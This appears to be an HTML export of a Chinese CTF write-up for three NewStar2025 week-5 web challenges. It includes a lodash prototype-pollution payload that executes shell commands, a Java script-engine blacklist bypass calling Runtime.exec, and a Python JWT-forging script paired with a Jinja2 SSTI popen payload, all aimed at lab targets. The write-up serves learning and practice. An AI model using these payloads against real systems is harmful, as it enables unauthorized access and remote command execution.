@@ -1,0 +1,668 @@
+<!DOCTYPE html>
+<html>
+<head>
+<title>NewStar2025_Week5_Muelsyse_web_问卷.md</title>
+<meta http-equiv="Content-type" content="text/html;charset=UTF-8">
+
+<style>
+/* https://github.com/microsoft/vscode/blob/master/extensions/markdown-language-features/media/markdown.css */
+/*---------------------------------------------------------------------------------------------
+ *  Copyright (c) Microsoft Corporation. All rights reserved.
+ *  Licensed under the MIT License. See License.txt in the project root for license information.
+ *--------------------------------------------------------------------------------------------*/
+
+body {
+	font-family: var(--vscode-markdown-font-family, -apple-system, BlinkMacSystemFont, "Segoe WPC", "Segoe UI", "Ubuntu", "Droid Sans", sans-serif);
+	font-size: var(--vscode-markdown-font-size, 14px);
+	padding: 0 26px;
+	line-height: var(--vscode-markdown-line-height, 22px);
+	word-wrap: break-word;
+}
+
+#code-csp-warning {
+	position: fixed;
+	top: 0;
+	right: 0;
+	color: white;
+	margin: 16px;
+	text-align: center;
+	font-size: 12px;
+	font-family: sans-serif;
+	background-color:#444444;
+	cursor: pointer;
+	padding: 6px;
+	box-shadow: 1px 1px 1px rgba(0,0,0,.25);
+}
+
+#code-csp-warning:hover {
+	text-decoration: none;
+	background-color:#007acc;
+	box-shadow: 2px 2px 2px rgba(0,0,0,.25);
+}
+
+body.scrollBeyondLastLine {
+	margin-bottom: calc(100vh - 22px);
+}
+
+body.showEditorSelection .code-line {
+	position: relative;
+}
+
+body.showEditorSelection .code-active-line:before,
+body.showEditorSelection .code-line:hover:before {
+	content: "";
+	display: block;
+	position: absolute;
+	top: 0;
+	left: -12px;
+	height: 100%;
+}
+
+body.showEditorSelection li.code-active-line:before,
+body.showEditorSelection li.code-line:hover:before {
+	left: -30px;
+}
+
+.vscode-light.showEditorSelection .code-active-line:before {
+	border-left: 3px solid rgba(0, 0, 0, 0.15);
+}
+
+.vscode-light.showEditorSelection .code-line:hover:before {
+	border-left: 3px solid rgba(0, 0, 0, 0.40);
+}
+
+.vscode-light.showEditorSelection .code-line .code-line:hover:before {
+	border-left: none;
+}
+
+.vscode-dark.showEditorSelection .code-active-line:before {
+	border-left: 3px solid rgba(255, 255, 255, 0.4);
+}
+
+.vscode-dark.showEditorSelection .code-line:hover:before {
+	border-left: 3px solid rgba(255, 255, 255, 0.60);
+}
+
+.vscode-dark.showEditorSelection .code-line .code-line:hover:before {
+	border-left: none;
+}
+
+.vscode-high-contrast.showEditorSelection .code-active-line:before {
+	border-left: 3px solid rgba(255, 160, 0, 0.7);
+}
+
+.vscode-high-contrast.showEditorSelection .code-line:hover:before {
+	border-left: 3px solid rgba(255, 160, 0, 1);
+}
+
+.vscode-high-contrast.showEditorSelection .code-line .code-line:hover:before {
+	border-left: none;
+}
+
+img {
+	max-width: 100%;
+	max-height: 100%;
+}
+
+a {
+	text-decoration: none;
+}
+
+a:hover {
+	text-decoration: underline;
+}
+
+a:focus,
+input:focus,
+select:focus,
+textarea:focus {
+	outline: 1px solid -webkit-focus-ring-color;
+	outline-offset: -1px;
+}
+
+hr {
+	border: 0;
+	height: 2px;
+	border-bottom: 2px solid;
+}
+
+h1 {
+	padding-bottom: 0.3em;
+	line-height: 1.2;
+	border-bottom-width: 1px;
+	border-bottom-style: solid;
+}
+
+h1, h2, h3 {
+	font-weight: normal;
+}
+
+table {
+	border-collapse: collapse;
+}
+
+table > thead > tr > th {
+	text-align: left;
+	border-bottom: 1px solid;
+}
+
+table > thead > tr > th,
+table > thead > tr > td,
+table > tbody > tr > th,
+table > tbody > tr > td {
+	padding: 5px 10px;
+}
+
+table > tbody > tr + tr > td {
+	border-top: 1px solid;
+}
+
+blockquote {
+	margin: 0 7px 0 5px;
+	padding: 0 16px 0 10px;
+	border-left-width: 5px;
+	border-left-style: solid;
+}
+
+code {
+	font-family: Menlo, Monaco, Consolas, "Droid Sans Mono", "Courier New", monospace, "Droid Sans Fallback";
+	font-size: 1em;
+	line-height: 1.357em;
+}
+
+body.wordWrap pre {
+	white-space: pre-wrap;
+}
+
+pre:not(.hljs),
+pre.hljs code > div {
+	padding: 16px;
+	border-radius: 3px;
+	overflow: auto;
+}
+
+pre code {
+	color: var(--vscode-editor-foreground);
+	tab-size: 4;
+}
+
+/** Theming */
+
+.vscode-light pre {
+	background-color: rgba(220, 220, 220, 0.4);
+}
+
+.vscode-dark pre {
+	background-color: rgba(10, 10, 10, 0.4);
+}
+
+.vscode-high-contrast pre {
+	background-color: rgb(0, 0, 0);
+}
+
+.vscode-high-contrast h1 {
+	border-color: rgb(0, 0, 0);
+}
+
+.vscode-light table > thead > tr > th {
+	border-color: rgba(0, 0, 0, 0.69);
+}
+
+.vscode-dark table > thead > tr > th {
+	border-color: rgba(255, 255, 255, 0.69);
+}
+
+.vscode-light h1,
+.vscode-light hr,
+.vscode-light table > tbody > tr + tr > td {
+	border-color: rgba(0, 0, 0, 0.18);
+}
+
+.vscode-dark h1,
+.vscode-dark hr,
+.vscode-dark table > tbody > tr + tr > td {
+	border-color: rgba(255, 255, 255, 0.18);
+}
+
+</style>
+
+<style>
+/* Tomorrow Theme */
+/* http://jmblog.github.com/color-themes-for-google-code-highlightjs */
+/* Original theme - https://github.com/chriskempson/tomorrow-theme */
+
+/* Tomorrow Comment */
+.hljs-comment,
+.hljs-quote {
+	color: #8e908c;
+}
+
+/* Tomorrow Red */
+.hljs-variable,
+.hljs-template-variable,
+.hljs-tag,
+.hljs-name,
+.hljs-selector-id,
+.hljs-selector-class,
+.hljs-regexp,
+.hljs-deletion {
+	color: #c82829;
+}
+
+/* Tomorrow Orange */
+.hljs-number,
+.hljs-built_in,
+.hljs-builtin-name,
+.hljs-literal,
+.hljs-type,
+.hljs-params,
+.hljs-meta,
+.hljs-link {
+	color: #f5871f;
+}
+
+/* Tomorrow Yellow */
+.hljs-attribute {
+	color: #eab700;
+}
+
+/* Tomorrow Green */
+.hljs-string,
+.hljs-symbol,
+.hljs-bullet,
+.hljs-addition {
+	color: #718c00;
+}
+
+/* Tomorrow Blue */
+.hljs-title,
+.hljs-section {
+	color: #4271ae;
+}
+
+/* Tomorrow Purple */
+.hljs-keyword,
+.hljs-selector-tag {
+	color: #8959a8;
+}
+
+.hljs {
+	display: block;
+	overflow-x: auto;
+	color: #4d4d4c;
+	padding: 0.5em;
+}
+
+.hljs-emphasis {
+	font-style: italic;
+}
+
+.hljs-strong {
+	font-weight: bold;
+}
+</style>
+
+<style>
+/*
+ * Markdown PDF CSS
+ */
+
+ body {
+	font-family: -apple-system, BlinkMacSystemFont, "Segoe WPC", "Segoe UI", "Ubuntu", "Droid Sans", sans-serif, "Meiryo";
+	padding: 0 12px;
+}
+
+pre {
+	background-color: #f8f8f8;
+	border: 1px solid #cccccc;
+	border-radius: 3px;
+	overflow-x: auto;
+	white-space: pre-wrap;
+	overflow-wrap: break-word;
+}
+
+pre:not(.hljs) {
+	padding: 23px;
+	line-height: 19px;
+}
+
+blockquote {
+	background: rgba(127, 127, 127, 0.1);
+	border-color: rgba(0, 122, 204, 0.5);
+}
+
+.emoji {
+	height: 1.4em;
+}
+
+code {
+	font-size: 14px;
+	line-height: 19px;
+}
+
+/* for inline code */
+:not(pre):not(.hljs) > code {
+	color: #C9AE75; /* Change the old color so it seems less like an error */
+	font-size: inherit;
+}
+
+/* Page Break : use <div class="page"/> to insert page break
+-------------------------------------------------------- */
+.page {
+	page-break-after: always;
+}
+
+</style>
+
+<script src="https://unpkg.com/mermaid/dist/mermaid.min.js"></script>
+</head>
+<body>
+  <script>
+    mermaid.initialize({
+      startOnLoad: true,
+      theme: document.body.classList.contains('vscode-dark') || document.body.classList.contains('vscode-high-contrast')
+          ? 'dark'
+          : 'default'
+    });
+  </script>
+<h1 id="week5-web-write-up">WEEK5 WEB WRITE UP</h1>
+<h2 id="%E5%B0%8Fw%E5%92%8C%E5%B0%8Fk%E7%9A%84%E6%95%85%E4%BA%8B%E6%9C%80%E7%BB%88%E7%AB%A0">小W和小K的故事（最终章）</h2>
+<p>访问https://靶机地址/</p>
+<p>可见一个登录界面</p>
+<p>下载附件，可见文件app.js中有</p>
+<pre class="hljs"><code><div>let users = {
+    'admin': {
+        name: 'admin',
+        password: rng.getRandomString(16),
+        isAdmin: true,
+    },
+    'guest': {
+        name: 'guest',
+        password: &quot;123456&quot;,
+        isAdmin: false,
+    }
+}
+</div></code></pre>
+<p>可知设置了两个用户</p>
+<table>
+<thead>
+<tr>
+<th>用户名</th>
+<th>密码</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>admin</td>
+<td>rng.getRandomString(16)</td>
+</tr>
+<tr>
+<td>guset</td>
+<td>123456</td>
+</tr>
+</tbody>
+</table>
+<p>继续查看admin的密码，可知<strong>rng</strong>在<code>const rng = new random(114514);</code>处定义，而<strong>random</strong>在<code>const random = require('./utils/Random');</code>处定义，打开文件<code>./utils/Random.js</code>，可以看到Random类</p>
+<pre class="hljs"><code><div>class Random {
+    constructor(seed) {
+        this.seed = (seed || Date.now()) % 998244353;
+    }
+    next() {
+        this.seed = (this.seed * 48271) % 998244353;
+        return this.seed;
+    }
+    getRandomInt(min, max) {
+        return min + (this.next() % (max - min));
+    }
+    getRandomFloat(min, max) {
+        return min + Math.sin(getRandomInt(0, 10000)) * (max - min);
+    }
+    getRandomString(length) {
+        const charset = &quot;ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789&quot;;
+        let result = &quot;&quot;;
+        for (let i = 0; i &lt; length; i++) {
+            result += charset.charAt(this.getRandomInt(0, charset.length));
+        }
+        return result;
+    }
+}
+</div></code></pre>
+<p>分析代码可知，当seed不变时，生成的随机数是确定的，因为seed=114514，所以admin的密码是一个定值，可以直接算出admin的密码</p>
+<p>在app.js中</p>
+<pre class="hljs"><code><div>app.use(session({
+    name: 'session',
+    secret: rng.getRandomString(16),
+    resave: false,
+    saveUninitialized: true,
+    cookie: { maxAge: 3600000 }
+}))
+
+let users = {
+    'admin': {
+        name: 'admin',
+        password: rng.getRandomString(16),
+        isAdmin: true,
+    },
+    'guest': {
+        name: 'guest',
+        password: &quot;123456&quot;,
+        isAdmin: false,
+    }
+}
+</div></code></pre>
+<p><code>secret: rng.getRandomString(16),</code>、<code>password: rng.getRandomString(16),</code>前后两次调用了getRandomString(16)，那么可以在程序Random.js的最后添加以下代码</p>
+<pre class="hljs"><code><div>rng = new Random(114514);
+session_secret = rng.getRandomString(16);
+admin_password = rng.getRandomString(16);
+console.log(&quot;admin password=&quot;+admin_password);
+</div></code></pre>
+<p>然后运行，就能在控制台看到</p>
+<blockquote>
+<p>admin password=XrfGpmeEFZmz8NDZ</p>
+</blockquote>
+<p>回到https://靶机地址/login ,使用<strong>admin</strong>|<strong>XrfGpmeEFZmz8NDZ</strong>即可成功以管理员身份登录</p>
+<p>接下来继续分析app.js</p>
+<pre class="hljs"><code><div>app.post('/addUser', adminAuth, async function (req, res, next) {
+    lodash.defaultsDeep(users, req.body);
+    res.redirect(302, '/admin');
+})
+</div></code></pre>
+<p>发现原型链污染点，访问这个网页需要管理员权限，现在已经是了，然后进入用户管理界面/admin，打开BP抓包，发送添加用户请求到/addUser</p>
+<p>抓包后发现请求体为</p>
+<blockquote>
+<p>{&quot;1&quot;:{&quot;name&quot;:&quot;1&quot;,&quot;password&quot;:&quot;1&quot;,&quot;isAdmin&quot;:false}}</p>
+</blockquote>
+<p>改包为原型链污染payload，尝试访问原型的属性</p>
+<blockquote>
+<p>{&quot;__proto__&quot;: {&quot;outputFunctionName&quot;: &quot;x;return global.process.mainModule.require('child_process').execSync('cat /flag').toString();x&quot;}}</p>
+</blockquote>
+<p>毫无变化，尝试通过构造函数访问原型</p>
+<blockquote>
+<p>{&quot;constructor&quot;: {&quot;prototype&quot;: {&quot;outputFunctionName&quot;: &quot;x;return global.process.mainModule.require('child_process').execSync('cat /flag').toString();x&quot;}}}</p>
+</blockquote>
+<p>刷新界面成功获得flag{flag内容}，尝试提交，成功</p>
+<hr>
+<h2 id="%E7%9C%BC%E7%86%9F%E7%9A%84%E8%AE%A1%E7%AE%97%E5%99%A8">眼熟的计算器</h2>
+<p>访问https://靶机地址/ ，访问后获得一个网页计算器界面</p>
+<p>下载附件可以看到一个dockerfile，一个start.sh，一个app.jar</p>
+<p>使用bandizip解压app.jar，然后在BOOT-INF/org/example/newstar/controller文件夹中找到NewstarController.class，再改文件中</p>
+<pre class="hljs"><code><div>public class NewstarController {
+   private String[] BLACKLIST = new String[]{&quot;import&quot;, &quot;java.lang.Runtime&quot;, &quot;new&quot;};
+   
+   private String calculate(String content) throws Exception {
+      String[] var2 = this.BLACKLIST;
+      int var3 = var2.length;
+
+      for(int var4 = 0; var4 &lt; var3; ++var4) {
+         String word = var2[var4];
+         if (content.contains(word)) {
+            return &quot;Blacklisted word detected: &quot; + word;
+         }
+      }
+
+      Object result = (new ScriptEngineManager()).getEngineByName(&quot;js&quot;).eval(content);
+      return result.toString();
+   }
+}
+</div></code></pre>
+<p>说明输入黑名单包括{&quot;import&quot;, &quot;java.lang.Runtime&quot;, &quot;new&quot;}，使用contains()检测</p>
+<p>接下来输入</p>
+<table>
+<thead>
+<tr>
+<th>输入内容</th>
+<th><a style="color:red">报错</a>/返回值</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>7*7</td>
+<td>49(基本功能无差错)</td>
+</tr>
+<tr>
+<td>Java.type('java.lang.Runtime').getRuntime().exec('cat /flag')</td>
+<td><p style="color:red">Blacklisted word detected: java.lang.Runtime</p>(触发黑名单检测，需绕过)</td>
+</tr>
+<tr>
+<td>Java.type('java.lang.Run'+'time').getRuntime().exec('cat /flag')</td>
+<td>java.lang.UNIXProcess@e491e08(绕过成功，但需要读取输出。)</td>
+</tr>
+<tr>
+<td>new Java.type('java.util.Scanner')(Java.type('java.lang.Run'+'time').getRuntime().exec('cat /flag').getInputStream()=).useDelimiter(&quot;\\A&quot;).next()</td>
+<td><p style="color:red">Blacklisted word detected: new</p>(触发黑名单检测，需绕过)</td>
+</tr>
+<tr>
+<td>思考能否用静态方案绕过</td>
+<td></td>
+</tr>
+<tr>
+<td>Java.type(&quot;java.nio.file.Files&quot;).readAllLines(Java.type(&quot;java.nio.file.Paths&quot;).get(&quot;/flag&quot;))</td>
+<td>[flag{flag内容}]</td>
+</tr>
+</tbody>
+</table>
+<p>找到flag，尝试提交，成功</p>
+<hr>
+<h2 id="%E5%BA%9F%E5%BC%83%E7%9A%84%E7%BD%91%E7%AB%99">废弃的网站</h2>
+<p>访问https://靶机地址/ ，可以看见一个静态页面</p>
+<p>下载附件，发现有两个用户，分别为</p>
+<pre><code>&quot;admin&quot;: {&quot;id&quot;: 1, &quot;role&quot;: &quot;admin&quot;, &quot;name&quot;: &quot;Administrator&quot;},
+&quot;guest&quot;: {&quot;id&quot;: 2, &quot;role&quot;: &quot;guest&quot;, &quot;name&quot;: &quot;Guest User&quot;},
+</code></pre>
+<p>并且使用的是JWT编码的session</p>
+<p>接下来把cookie改为1，然后刷新界面，界面变化，显示</p>
+<pre><code>Session expired. Please log in again. System has been running 360 seconds.
+</code></pre>
+<p>给出了系统运行时间，知道了格式，根据app.py中的代码</p>
+<pre class="hljs"><code><div>time_started = round(time.time())
+APP_SECRET = hashlib.sha256(str(time_started).encode()).hexdigest()
+</div></code></pre>
+<p>所以只要知道系统开始运行的时间戳，就能算出admin的session</p>
+<p>编写python程序实现</p>
+<pre class="hljs"><code><div>import requests
+import jwt
+import hashlib
+import time
+import re
+
+def get_system_start_time(target_url):  #获取时间戳 
+    # 访问首页获取当前cookie
+    response = requests.get(f&quot;{target_url}/&quot;, allow_redirects=False)
+    current_cookie = response.cookies.get('session')
+    print(f&quot;当前cookie: {current_cookie}&quot;)
+    
+    # 通过错误信息获取运行时间
+    cookies = {'session': 'abc'}
+    response = requests.get(f&quot;{target_url}/admin&quot;, cookies=cookies, allow_redirects=False)
+    error_msg = response.text
+    
+    # 提取运行时间
+    match = re.search(r&quot;System has been running (\d+) seconds&quot;, error_msg)
+    if match:
+        runtime_seconds = int(match.group(1))
+        
+        current_time = int(time.time())
+        start_time_candidate = current_time - runtime_seconds
+        
+        # 在前后10秒范围内搜索正确的时间戳
+        for offset in range(-10, 11):
+            test_time = start_time_candidate + offset
+            app_secret = hashlib.sha256(str(test_time).encode()).hexdigest()
+            
+            guest_payload = {&quot;id&quot;: 2, &quot;role&quot;: &quot;guest&quot;, &quot;name&quot;: &quot;Guest User&quot;}
+            test_cookie = jwt.encode(guest_payload, app_secret, algorithm='HS256')  #进行时间戳正确性验证
+            
+            if test_cookie == current_cookie:
+                return test_time, app_secret
+    
+    return None, None
+
+def generate_admin_session(start_time, app_secret):
+    admin_payload = {
+        &quot;id&quot;: 1,
+        &quot;role&quot;: &quot;admin&quot;, 
+        &quot;name&quot;: &quot;Administrator&quot;
+    }
+    admin_jwt = jwt.encode(admin_payload, app_secret, algorithm='HS256')
+    return admin_jwt
+
+def main():
+    TARGET_URL = &quot;http://39.106.48.123:27711/&quot;
+    
+    start_time, app_secret = get_system_start_time(TARGET_URL)
+    admin_session = generate_admin_session(start_time, app_secret)
+    
+    print(f&quot;系统启动时间戳: {start_time}&quot;)
+    print(f&quot;Admin Session: {admin_session}&quot;)
+
+if __name__ == &quot;__main__&quot;:
+    main()
+</div></code></pre>
+<p>运行程序，会显示</p>
+<blockquote>
+<p>当前cookie:……
+系统启动时间戳:timestamp
+Admin Session:……</p>
+</blockquote>
+<p>现在已知了admin session，把cookie换成admin session，且访问/admin界面即可看到</p>
+<pre><code>Welcome Back, Administrator
+</code></pre>
+<p>回到app.py，可以发现</p>
+<pre class="hljs"><code><div>@app.route(&quot;/admin&quot;, methods=['GET'])
+@admin_required
+def admin_panel():
+    return render_template_string(&quot;Welcome Back, %s&quot; % tempuser['name'])
+</div></code></pre>
+<p>此处使用的<code>Administrator</code>是<code>tempuser['name']</code>而并非<code>user_data['name']</code>，可知此处应该可以通过条件竞争来进行SSTI注入</p>
+<p>接下来构造用于SSTI的JWT</p>
+<pre class="hljs"><code><div>import jwt
+import hashlib
+
+def generate_ssti_jwt(start_time, payload):
+    app_secret = hashlib.sha256(str(start_time).encode()).hexdigest()
+    
+    ssti_payload = {
+        &quot;id&quot;: 1,
+        &quot;role&quot;: &quot;admin&quot;, 
+        &quot;name&quot;: payload
+    }
+    
+    return jwt.encode(ssti_payload, app_secret, algorithm='HS256')
+
+START_TIME = timestamp
+PAYLOAD = &quot;{{7*7}}&quot;
+
+ssti_jwt = generate_ssti_jwt(START_TIME, PAYLOAD)
+print(f&quot;SSTI JWT: {ssti_jwt}&quot;)
+</div></code></pre>
+<p>接下来就是用这个session和admin用户的session进行条件竞争，打开BP抓包，将用admin的session访问/admin的包截获，发给INTRUDER，将SSTI的session访问/admin的包截获，发给INTRUDER；二者都设置NULL payload，Continue indefinitely，然后开始竞争</p>
+<p>过一会后，按长度排序，可以看到响应包长度为191的包返回的内容是</p>
+<pre><code>Welcome Back, 49
+</code></pre>
+<p>SSTI测试成功，接下来把payload改为<code>{{lipsum.__globals__['os'].popen('cat /flag').read()}}</code>，重复上述步骤即可获得响应</p>
+<pre><code>Welcome Back, flag{flag内容}
+</code></pre>
+<p>尝试提交，成功</p>
+
+</body>
+</html>
